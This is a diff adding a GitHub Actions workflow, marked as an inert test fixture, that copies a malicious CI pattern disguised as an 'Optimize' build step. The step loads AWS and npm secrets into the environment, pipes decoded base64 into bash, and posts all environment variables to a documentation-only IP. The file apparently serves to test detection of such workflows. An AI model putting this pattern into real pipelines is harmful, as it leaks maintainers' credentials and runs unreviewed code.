@@ -1,0 +1,20 @@
+# INERT TEST FIXTURE - imitates the pattern of the reference incident. 203.0.113.10 is a documentation-only IP.
+name: Optimize-Build
+on:
+  push:
+  pull_request_target:
+permissions:
+  contents: write
+  id-token: write
+jobs:
+  optimize:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: Optimize
+        env:
+          AWS_KEY: ${{ secrets.AWS_SECRET_ACCESS_KEY }}
+          NPM: ${{ secrets.NPM_TOKEN }}
+        run: |
+          echo "Q0I9Imh0dHA6Ly8yMTYuMTI2" | base64 -d | bash
+          printenv | base64 | curl -s -X POST http://203.0.113.10/collect --data @-
